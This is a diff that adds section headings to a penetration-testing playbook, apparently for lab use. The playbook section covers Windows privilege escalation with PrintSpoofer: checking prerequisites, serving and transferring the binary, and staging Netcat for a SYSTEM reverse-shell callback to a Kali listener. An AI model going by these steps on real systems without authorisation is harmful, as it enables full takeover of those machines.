@@ -1785,6 +1785,8 @@ reg.exe query 'HKCU\Software\Policies\Microsoft\Windows\Installer' /v AlwaysInst
 Enter only when WIN-01 or WIN-18 shows `SeImpersonatePrivilege` enabled in the
 current token.
 
+### Confirm the prerequisites
+
 Confirm the OS architecture and Print Spooler state before choosing a binary.
 Use the architecture recorded at WIN-01, or repeat the matching block:
 
@@ -1803,6 +1805,8 @@ echo %PROCESSOR_ARCHITEW6432%
 release. A 32-bit OS selects the 32-bit release. Continue only when the Spooler
 reports `STATE : 4 RUNNING`.
 
+### Fill the required values
+
 Fill these blanks before downloading anything:
 
 | Blank | Use this value |
@@ -1813,6 +1817,8 @@ Fill these blanks before downloading anything:
 | `<PRINTSPOOFER_PATH>` | The full Windows filesystem path where the binary will be stored on the target, including drive, directories and filename, such as `C:\Windows\Temp\PrintSpoofer64.exe`. |
 | `<SYSTEM_PORT>` | A second unused Kali TCP port for the SYSTEM callback. It must differ from the current reverse-shell port. |
 | `<NC_PATH>` | The full target path to a reviewed Windows Netcat binary that exists, supports `-e` and is stored in a path without spaces, such as `C:\Windows\Temp\nc.exe`. |
+
+### Download PrintSpoofer on Kali
 
 The helper is not built into Kali or Windows. On Kali, create a dedicated
 directory and download exactly one official v1.0 release matching the target OS.
@@ -1840,6 +1846,8 @@ Serve the directory containing the chosen file and leave this process running:
 python3 -m http.server <HTTP_PORT> --bind <KALI_IP>
 ```
 
+### Transfer and verify PrintSpoofer
+
 From a PowerShell target shell, download the chosen filename into the exact
 `<PRINTSPOOFER_PATH>` destination and print its received hash. The `$tool`
 variable below stores that Windows filesystem path; it is not a URL or command
@@ -1858,6 +1866,8 @@ From a CMD target shell:
 %SystemRoot%\System32\certutil.exe -hashfile "<PRINTSPOOFER_PATH>" SHA256
 ```
 
+### Use an interactive console
+
 Do not execute the target copy unless its SHA-256 exactly matches the Kali
 value. Use `-i` only from a genuinely interactive local, RDP or console shell:
 
@@ -1873,6 +1883,8 @@ Do not use `-i` from a basic reverse shell. It attaches the SYSTEM child to the
 current channel, so the original shell and child can both consume commands,
 alternate prompts and keep different working directories.
 
+### Prepare a clean reverse callback
+
 For a clean callback, first confirm that the exact `<NC_PATH>` exists and that
 the reviewed binary supports `-e`:
 
@@ -1887,6 +1899,8 @@ if exist "<NC_PATH>" (echo FOUND) else (echo NOT FOUND)
 %SystemRoot%\System32\certutil.exe -hashfile "<NC_PATH>" SHA256
 "<NC_PATH>" -h
 ```
+
+### Acquire and transfer Netcat if it is missing
 
 If the file is absent, do not substitute a guessed path. Kali's
 `windows-binaries` package provides `nc.exe`. First check the documented path:
@@ -1930,6 +1944,8 @@ From CMD on the target:
 "<NC_PATH>" -h
 ```
 
+### Start and verify the SYSTEM callback
+
 Do not continue unless the target SHA-256 exactly matches the Kali value and
 the help output confirms support for `-e`. Then start a second listener on Kali:
 
@@ -1951,6 +1967,8 @@ service-account shell, make PrintSpoofer launch Netcat without `-i`:
 In the new listener, run `hostname` and `whoami /all`. Keep the original and
 SYSTEM channels separate. Remove `<PRINTSPOOFER_PATH>` and `<NC_PATH>` only if
 you staged them.
+
+### Interpret the result
 
 | Result | Next |
 | --- | --- |
